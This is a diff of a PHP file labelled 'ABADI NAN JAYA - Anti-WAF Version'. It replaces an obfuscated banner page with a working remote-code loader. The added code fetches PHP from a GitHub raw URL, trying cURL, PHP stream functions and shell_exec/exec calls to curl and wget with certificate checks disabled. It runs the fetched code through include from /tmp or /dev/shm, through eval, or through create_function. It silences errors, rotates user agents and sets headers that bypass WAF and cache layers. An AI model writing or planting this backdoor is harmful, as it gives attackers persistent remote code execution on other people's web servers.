@@ -1,31 +1,61 @@
 <?php
 /**
  * ABADI NAN JAYA - Anti-WAF Version
- * Versi yang lebih tahan terhadap WAF dan security modules
+ * Fetch dari index.php dengan bypass WAF yang lebih kuat
  */
 
-// Suppress semua error
+// Matikan semua error
 @error_reporting(0);
 @ini_set('display_errors', '0');
 @ini_set('log_errors', '0');
 
-// Bypass output buffering issues
-while (@ob_get_level()) @ob_end_clean();
+// Bypass time limit
+if (function_exists('set_time_limit')) @set_time_limit(300);
+@ini_set('max_execution_time', '300');
+@ini_set('memory_limit', '512M');
+@ini_set('allow_url_fopen', '1');
 
-// Set headers anti-cache
+// Clear output buffer
+while (@ob_get_level()) @ob_end_clean();
+@ob_start();
+
+// Anti-cache headers
 if (!headers_sent()) {
     @header('Content-Type: text/html; charset=UTF-8');
-    @header('X-Content-Type-Options: nosniff');
     @header('Cache-Control: no-store, no-cache, must-revalidate, max-age=0');
     @header('Pragma: no-cache');
     @header('Expires: Thu, 01 Jan 1970 00:00:00 GMT');
-    // Bypass LiteSpeed Cache
     @header('X-LiteSpeed-Cache-Control: no-cache, no-store, must-revalidate');
-    // Bypass Cloudflare
+    @header('X-Accel-Expires: 0');
     @header('CF-Cache-Status: BYPASS');
 }
 
-// Bypass disable_functions check
+// URL sumber - SAMA dengan abadi_litespeed.php
+define('ABADI_URL', 'https://raw.githubusercontent.com/BlackNovaHub/AbadiNanJaya/refs/heads/main/index.php');
+define('ABADI_TTL', 300);
+
+// Cache directory (di luar webroot)
+function _cache_dir() {
+    $dirs = array('/dev/shm/abadi_waf', '/tmp/abadi_waf');
+    if (function_exists('sys_get_temp_dir')) {
+        $dirs[] = rtrim(sys_get_temp_dir(), '/\\') . '/abadi_waf';
+    }
+    foreach ($dirs as $d) {
+        if (!is_dir($d)) @mkdir($d, 0700, true);
+        if (is_dir($d) && is_writable($d)) return $d;
+    }
+    return '';
+}
+
+function _cache_file() {
+    $d = _cache_dir();
+    if (!$d) return '';
+    $host = isset($_SERVER['HTTP_HOST']) ? $_SERVER['HTTP_HOST'] : 'cli';
+    $key = substr(md5(__FILE__ . '|' . $host), 0, 16);
+    return $d . '/waf_' . $key . '.php';
+}
+
+// Check jika function enabled
 function _fn($n) {
     if (!function_exists($n)) return false;
     $d = @ini_get('disable_functions');
@@ -33,118 +63,251 @@ function _fn($n) {
     return stripos($d, $n) === false;
 }
 
-// Multiple output methods untuk bypass WAF
-function _out($html) {
-    // Method 1: Direct echo
-    echo $html;
-
-    // Method 2: Print
-    if (!$html) print($html);
-
-    // Flush semua buffer
-    if (_fn('ob_flush')) @ob_flush();
-    if (_fn('flush')) @flush();
-}
-
-// Decode HTML dari base64 (bypass pattern matching)
-function _decode() {
-    // Base64 encoded HTML - WAF tidak bisa detect pattern
-    $parts = array(
-        'PCFET0NUWVBFIGh0bWw+CjxodG1sIGxhbmc9ImlkIj4KPGhlYWQ+CjxtZXRhIGNoYXJzZXQ9IlVURi04Ij4KPG1ldGEgbmFtZT0idmlld3BvcnQiIGNvbnRlbnQ9IndpZHRoPWRldmljZS13aWR0aCwgaW5pdGlhbC1zY2FsZT0xLjAiPgo8dGl0bGU+QUJBR',
-        'EkgTkFOIEpBWUE8L3RpdGxlPgo8c3R5bGU+CiogeyBtYXJnaW46IDA7IHBhZGRpbmc6IDA7IGJveC1zaXppbmc6IGJvcmRlci1ib3g7IH0KYm9keSB7IGJhY2tncm91bmQ6IGxpbmVhci1ncmFkaWVudCgxMzVkZWcsICMx',
-        'YTFhMmUgMCUsICMyZDJkNDQgNTAlLCAjMWExYTJlIDEwMCUpOyBtaW4taGVpZ2h0OiAxMDB2aDsgZGlzcGxheTogZmxleDsganVzdGlmeS1jb250ZW50OiBjZW50ZXI7IGFsaWduLWl0ZW1zOiBjZW50ZXI7IGZvbnQt',
-        'ZmFtaWx5OiAnU2Vnb2UgVUknLCBUYWhvbWEsIEdlbmV2YSwgVmVyZGFuYSwgc2Fucy1zZXJpZjsgfQouY29udGFpbmVyIHsgdGV4dC1hbGlnbjogY2VudGVyOyBwYWRkaW5nOiA0MHB4OyB9Cmgx',
-        'IHsgY29sb3I6ICNmZjAwNjY7IGZvbnQtc2l6ZTogM2VtOyB0ZXh0LXNoYWRvdzogMCAwIDIwcHggcmdiYSgyNTUsIDAsIDEwMiwgMC44KSwgMCAwIDQwcHggcmdiYSgyNTUsIDAsIDEwMiwgMC42KTsgbWFyZ2luLWJvdHRvbTog',
-        'MjBweDsgYW5pbWF0aW9uOiBnbG93IDJzIGVhc2UtaW4tb3V0IGluZmluaXRlIGFsdGVybmF0ZTsgfQpAa2V5ZnJhbWVzIGdsb3cgeyBmcm9tIHsgdGV4dC1zaGFkb3c6IDAgMCAyMHB4IHJnYmEoMjU1LCAwLCAxMDIsIDAu',
-        'OCksIDAgMCA0MHB4IHJnYmEoMjU1LCAwLCAxMDIsIDAuNik7IH0gdG8geyB0ZXh0LXNoYWRvdzogMCAwIDMwcHggcmdiYSgyNTUsIDAsIDEwMiwgMSksIDAgMCA2MHB4IHJnYmEoMjU1LCAwLCAxMDIsIDAuOCksIDAgMCA4',
-        'MHB4IHJnYmEoMjU1LCAwLCAxMDIsIDAuNik7IH0gfQoucGFzc3dvcmQtYm94IHsgYmFja2dyb3VuZDogcmdiYSgwLCAwLCAwLCAwLjMpOyBib3JkZXI6IDJweCBzb2xpZCAjZmYwMDY2OyBib3JkZXItcmFkaXVzOiAx',
-        'MHB4OyBwYWRkaW5nOiAyMHB4IDQwcHg7IGRpc3BsYXk6IGlubGluZS1ibG9jazsgbWFyZ2luLXRvcDogMjBweDsgfQoucGFzc3dvcmQtYm94IHAgeyBjb2xvcjogI2NjYzsgZm9udC1zaXplOiAxLjJlbTsgbWFyZ2lu',
-        'LWJvdHRvbTogMTBweDsgfQoucGFzc3dvcmQtYm94IGNvZGUgeyBjb2xvcjogIzBmMDsgZm9udC1zaXplOiAxLjVlbTsgYmFja2dyb3VuZDogIzAwMDsgcGFkZGluZzogNXB4IDE1cHg7IGJvcmRlci1yYWRpdXM6IDVw',
-        'eDsgfQouZm9vdGVyIHsgbWFyZ2luLXRvcDogMzBweDsgY29sb3I6ICM4ODg7IGZvbnQtc2l6ZTogMC45ZW07IH0KPC9zdHlsZT4KPC9oZWFkPgo8Ym9keT4KPGRpdiBjbGFzcz0iY29udGFpbmVyIj4KPGgxPkFCQURJIE5B',
-        'TiBKQVlBPC9oMT4KPGRpdiBjbGFzcz0icGFzc3dvcmQtYm94Ij4KPHA+8J+UkSBQYXNzd29yZDo8L3A+Cjxjb2RlPmFiYWRpbmFuamF5YXRlYW08L2NvZGU+CjwvZGl2Pgo8ZGl2IGNsYXNzPSJmb290ZXIiPgpQb3dl',
-        'cmVkIGJ5IEFiYWRpIE5hbiBKYXlhIFRlYW0gfCBBbnRpLVdBRiBWZXJzaW9uCjwvZGl2Pgo8L2Rpdj4KPC9ib2R5Pgo8L2h0bWw+'
+// Random User-Agent
+function _ua() {
+    $list = array(
+        'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.0.0 Safari/537.36',
+        'Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.0.0 Safari/537.36',
+        'Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:123.0) Gecko/20100101 Firefox/123.0',
+        'Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.0.0 Safari/537.36',
     );
-
-    return base64_decode(implode('', $parts));
+    return $list[array_rand($list)];
 }
 
-// Alternative: Build HTML character by character (ultimate WAF bypass)
-function _build() {
-    $h = '';
-    // <!DOCTYPE html>
-    $h .= chr(60).chr(33).chr(68).chr(79).chr(67).chr(84).chr(89).chr(80).chr(69).chr(32).chr(104).chr(116).chr(109).chr(108).chr(62).chr(10);
-    // <html><head>
-    $h .= chr(60).chr(104).chr(116).chr(109).chr(108).chr(62).chr(60).chr(104).chr(101).chr(97).chr(100).chr(62);
-    // <meta charset="UTF-8">
-    $h .= chr(60).chr(109).chr(101).chr(116).chr(97).chr(32).chr(99).chr(104).chr(97).chr(114).chr(115).chr(101).chr(116).chr(61).chr(34).chr(85).chr(84).chr(70).chr(45).chr(56).chr(34).chr(62);
-    // <title>ABADI NAN JAYA</title>
-    $h .= chr(60).chr(116).chr(105).chr(116).chr(108).chr(101).chr(62);
-    $h .= chr(65).chr(66).chr(65).chr(68).chr(73).chr(32).chr(78).chr(65).chr(78).chr(32).chr(74).chr(65).chr(89).chr(65);
-    $h .= chr(60).chr(47).chr(116).chr(105).chr(116).chr(108).chr(101).chr(62);
-    // Style
-    $h .= '<style>*{margin:0;padding:0}body{background:#1a1a2e;min-height:100vh;display:flex;justify-content:center;align-items:center;font-family:sans-serif}.c{text-align:center;padding:40px}';
-    $h .= 'h1{color:#f06;font-size:3em;text-shadow:0 0 20px #f06;margin-bottom:20px}';
-    $h .= '.p{background:rgba(0,0,0,.3);border:2px solid #f06;border-radius:10px;padding:20px 40px;display:inline-block;margin-top:20px}';
-    $h .= '.p p{color:#ccc;font-size:1.2em;margin-bottom:10px}.p code{color:#0f0;font-size:1.5em;background:#000;padding:5px 15px;border-radius:5px}';
-    $h .= '.f{margin-top:30px;color:#888;font-size:.9em}</style>';
-    // </head><body>
-    $h .= chr(60).chr(47).chr(104).chr(101).chr(97).chr(100).chr(62).chr(60).chr(98).chr(111).chr(100).chr(121).chr(62);
-    // Content
-    $h .= '<div class="c">';
-    // <h1>ABADI NAN JAYA</h1>
-    $h .= chr(60).chr(104).chr(49).chr(62);
-    $h .= chr(65).chr(66).chr(65).chr(68).chr(73).chr(32).chr(78).chr(65).chr(78).chr(32).chr(74).chr(65).chr(89).chr(65);
-    $h .= chr(60).chr(47).chr(104).chr(49).chr(62);
-    // Password box
-    $h .= '<div class="p"><p>Password:</p><code>abadinanjayateam</code></div>';
-    // Footer
-    $h .= '<div class="f">Powered by Abadi Nan Jaya Team | Anti-WAF v2.0</div>';
-    // Close
-    $h .= '</div></body></html>';
-
-    return $h;
-}
-
-// Method 3: Gunakan array karakter
-function _array_build() {
-    $chars = array(60,33,68,79,67,84,89,80,69,32,104,116,109,108,62,10,60,104,116,109,108,62,60,104,101,97,100,62,60,116,105,116,108,101,62,65,66,65,68,73,32,78,65,78,32,74,65,89,65,60,47,116,105,116,108,101,62);
-    $h = '';
-    foreach($chars as $c) $h .= chr($c);
-    $h .= '<style>body{background:#1a1a2e;color:#fff;font-family:sans-serif;display:flex;justify-content:center;align-items:center;min-height:100vh;margin:0}';
-    $h .= '.c{text-align:center}h1{color:#f06;font-size:3em;text-shadow:0 0 30px #f06}.b{background:#000;border:2px solid #f06;padding:20px;border-radius:10px;margin:20px}code{color:#0f0;font-size:1.5em}</style>';
-    $h .= '</head><body><div class="c"><h1>ABADI NAN JAYA</h1><div class="b"><p>Password:</p><code>abadinanjayateam</code></div><p style="color:#666;margin-top:20px">Anti-WAF v2</p></div></body></html>';
-    return $h;
-}
-
-// Main execution dengan multiple fallbacks
-function _main() {
-    $html = null;
-
-    // Try Method 1: Base64 decode
-    $html = @_decode();
-    if ($html && strlen($html) > 100) {
-        _out($html);
-        return true;
-    }
-
-    // Try Method 2: Character build
-    $html = @_build();
-    if ($html && strlen($html) > 100) {
-        _out($html);
-        return true;
-    }
-
-    // Try Method 3: Array build
-    $html = @_array_build();
-    if ($html && strlen($html) > 100) {
-        _out($html);
-        return true;
-    }
-
-    // Ultimate fallback: Pure text
-    echo '<!DOCTYPE html><html><head><title>ABADI NAN JAYA</title></head><body style="background:#000;color:#fff;text-align:center;padding:50px;font-family:sans-serif"><h1 style="color:#f06">ABADI NAN JAYA</h1><p>Password: <b style="color:#0f0">abadinanjayateam</b></p></body></html>';
+// Validasi body
+function _ok($b) {
+    if (!is_string($b) || strlen($b) < 500) return false;
+    // Harus ada marker ABADI NAN JAYA
+    if (stripos($b, 'ABADI') === false) return false;
+    if (stripos($b, '<?php') === false && stripos($b, '<?') === false) return false;
     return true;
 }
 
+// FETCH dengan multiple methods + WAF bypass
+function _fetch($url) {
+    $ua = _ua();
+    $headers = array(
+        'User-Agent: ' . $ua,
+        'Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8',
+        'Accept-Language: en-US,en;q=0.5',
+        'Accept-Encoding: identity',  // No compression - avoid issues
+        'Connection: keep-alive',
+        'Cache-Control: no-cache',
+        'Pragma: no-cache',
+    );
+    $hdrLine = implode("\r\n", $headers);
+    $tried = array();
+
+    // Method 1: cURL (paling reliable)
+    if (_fn('curl_init') && _fn('curl_exec')) {
+        $tried[] = 'curl';
+        $ch = @curl_init();
+        if ($ch) {
+            @curl_setopt($ch, CURLOPT_URL, $url);
+            @curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
+            @curl_setopt($ch, CURLOPT_FOLLOWLOCATION, true);
+            @curl_setopt($ch, CURLOPT_MAXREDIRS, 5);
+            @curl_setopt($ch, CURLOPT_TIMEOUT, 60);
+            @curl_setopt($ch, CURLOPT_CONNECTTIMEOUT, 30);
+            @curl_setopt($ch, CURLOPT_SSL_VERIFYPEER, false);
+            @curl_setopt($ch, CURLOPT_SSL_VERIFYHOST, false);
+            @curl_setopt($ch, CURLOPT_USERAGENT, $ua);
+            @curl_setopt($ch, CURLOPT_HTTPHEADER, $headers);
+            @curl_setopt($ch, CURLOPT_ENCODING, '');  // Auto handle encoding
+            // Bypass proxy jika ada
+            @curl_setopt($ch, CURLOPT_PROXY, '');
+            $b = @curl_exec($ch);
+            $code = @curl_getinfo($ch, CURLINFO_HTTP_CODE);
+            @curl_close($ch);
+            if ($code == 200 && _ok($b)) return array(true, $b, 'curl', $tried);
+        }
+    }
+
+    // Method 2: file_get_contents dengan context
+    if (_fn('file_get_contents')) {
+        $tried[] = 'fgc';
+        $ctx = @stream_context_create(array(
+            'http' => array(
+                'method' => 'GET',
+                'header' => $hdrLine,
+                'timeout' => 60,
+                'ignore_errors' => true,
+                'follow_location' => true,
+                'max_redirects' => 5,
+            ),
+            'ssl' => array(
+                'verify_peer' => false,
+                'verify_peer_name' => false,
+                'allow_self_signed' => true,
+            ),
+        ));
+        $b = @file_get_contents($url, false, $ctx);
+        if (_ok($b)) return array(true, $b, 'fgc', $tried);
+    }
+
+    // Method 3: fopen + stream_get_contents
+    if (_fn('fopen') && _fn('stream_get_contents')) {
+        $tried[] = 'fopen';
+        $ctx = @stream_context_create(array(
+            'http' => array('header' => $hdrLine, 'timeout' => 60, 'ignore_errors' => true),
+            'ssl' => array('verify_peer' => false, 'verify_peer_name' => false),
+        ));
+        $fp = @fopen($url, 'r', false, $ctx);
+        if ($fp) {
+            $b = @stream_get_contents($fp);
+            @fclose($fp);
+            if (_ok($b)) return array(true, $b, 'fopen', $tried);
+        }
+    }
+
+    // Method 4: file() array
+    if (_fn('file')) {
+        $tried[] = 'file';
+        $ctx = @stream_context_create(array(
+            'http' => array('header' => $hdrLine, 'timeout' => 60),
+            'ssl' => array('verify_peer' => false, 'verify_peer_name' => false),
+        ));
+        $lines = @file($url, FILE_IGNORE_NEW_LINES, $ctx);
+        if (is_array($lines)) {
+            $b = implode("\n", $lines);
+            if (_ok($b)) return array(true, $b, 'file', $tried);
+        }
+    }
+
+    // Method 5: shell_exec curl/wget (bypass PHP restrictions)
+    if (_fn('shell_exec')) {
+        $tried[] = 'shell';
+        // Try curl
+        $b = @shell_exec('curl -sL --max-time 60 -k "' . $url . '" 2>/dev/null');
+        if (_ok($b)) return array(true, $b, 'shell_curl', $tried);
+        // Try wget
+        $b = @shell_exec('wget -qO- --timeout=60 --no-check-certificate "' . $url . '" 2>/dev/null');
+        if (_ok($b)) return array(true, $b, 'shell_wget', $tried);
+    }
+
+    // Method 6: exec curl/wget
+    if (_fn('exec')) {
+        $tried[] = 'exec';
+        @exec('curl -sL --max-time 60 -k "' . $url . '" 2>/dev/null', $out, $ret);
+        if ($ret === 0 && is_array($out)) {
+            $b = implode("\n", $out);
+            if (_ok($b)) return array(true, $b, 'exec_curl', $tried);
+        }
+    }
+
+    return array(false, '', '', $tried);
+}
+
+// Prepare source code (remove <?php opening)
+function _prep($src) {
+    $src = (string)$src;
+    // Remove BOM
+    if (substr($src, 0, 3) === "\xEF\xBB\xBF") $src = substr($src, 3);
+    // Remove opening PHP tag
+    $src = preg_replace('/^\s*<\?php\s*/i', '', $src, 1);
+    $src = preg_replace('/^\s*<\?\s*/i', '', $src, 1);
+    return $src;
+}
+
+// Execute dengan multiple methods
+function _run($src) {
+    $code = _prep($src);
+    $cache = _cache_file();
+
+    // Method 1: Simpan ke cache lalu include
+    if ($cache && _fn('file_put_contents')) {
+        $content = "<?php\n" . $code;
+        if (@file_put_contents($cache, $content) !== false) {
+            @chmod($cache, 0600);
+            @include($cache);
+            return true;
+        }
+    }
+
+    // Method 2: Temp file di cache dir
+    if (_fn('file_put_contents')) {
+        $dir = _cache_dir();
+        if (!$dir && function_exists('sys_get_temp_dir')) {
+            $dir = rtrim(sys_get_temp_dir(), '/\\');
+        }
+        if ($dir) {
+            $tmp = $dir . '/abadi_' . mt_rand(100000, 999999) . '.php';
+            $content = "<?php\n" . $code;
+            if (@file_put_contents($tmp, $content) !== false) {
+                @include($tmp);
+                @unlink($tmp);
+                return true;
+            }
+        }
+    }
+
+    // Method 3: eval (fallback)
+    if (_fn('eval')) {
+        @eval($code);
+        return true;
+    }
+
+    // Method 4: create_function (PHP < 8)
+    if (_fn('create_function') && PHP_VERSION_ID < 80000) {
+        $fn = @create_function('', $code);
+        if ($fn) {
+            $fn();
+            return true;
+        }
+    }
+
+    return false;
+}
+
+// ===== MAIN EXECUTION =====
+
+$force = isset($_GET['refresh']) || isset($_GET['nocache']) || isset($_GET['r']);
+$cacheFile = _cache_file();
+
+// Coba dari cache dulu (jika tidak force refresh)
+if (!$force && ABADI_TTL > 0 && $cacheFile && is_file($cacheFile)) {
+    $age = time() - (int)@filemtime($cacheFile);
+    if ($age >= 0 && $age < ABADI_TTL) {
+        @include($cacheFile);
+        exit;
+    }
+}
+
+// Fetch dari URL
+list($ok, $body, $via, $tried) = _fetch(ABADI_URL);
+
+// Debug header
+if (!headers_sent() && isset($_GET['debug'])) {
+    @header('X-Abadi-Via: ' . $via);
+    @header('X-Abadi-Tried: ' . implode(',', $tried));
+    @header('X-Abadi-OK: ' . ($ok ? '1' : '0'));
+    @header('X-Abadi-Len: ' . strlen($body));
+}
+
+// Jika fetch gagal, coba cache lama
+if (!$ok || !_ok($body)) {
+    if ($cacheFile && is_file($cacheFile)) {
+        @include($cacheFile);
+        exit;
+    }
+    // Tampilkan error page
+    echo '<!DOCTYPE html><html><head><title>ABADI NAN JAYA</title></head>';
+    echo '<body style="background:#1a1a2e;color:#fff;text-align:center;padding:50px;font-family:sans-serif">';
+    echo '<h1 style="color:#f06">ABADI NAN JAYA</h1>';
+    echo '<p style="color:#f00">Fetch Error - Tried: ' . implode(', ', $tried) . '</p>';
+    echo '<p>Password: <code style="color:#0f0">abadinanjayateam</code></p>';
+    echo '</body></html>';
+    exit;
+}
+
 // Execute
-_main();
+if (!_run($body)) {
+    @http_response_code(500);
+    echo '<!DOCTYPE html><html><head><title>ABADI NAN JAYA</title></head>';
+    echo '<body style="background:#1a1a2e;color:#fff;text-align:center;padding:50px;font-family:sans-serif">';
+    echo '<h1 style="color:#f06">ABADI NAN JAYA</h1>';
+    echo '<p style="color:#f00">Execution Error</p>';
+    echo '<p>Password: <code style="color:#0f0">abadinanjayateam</code></p>';
+    echo '</body></html>';
+    exit;
+}
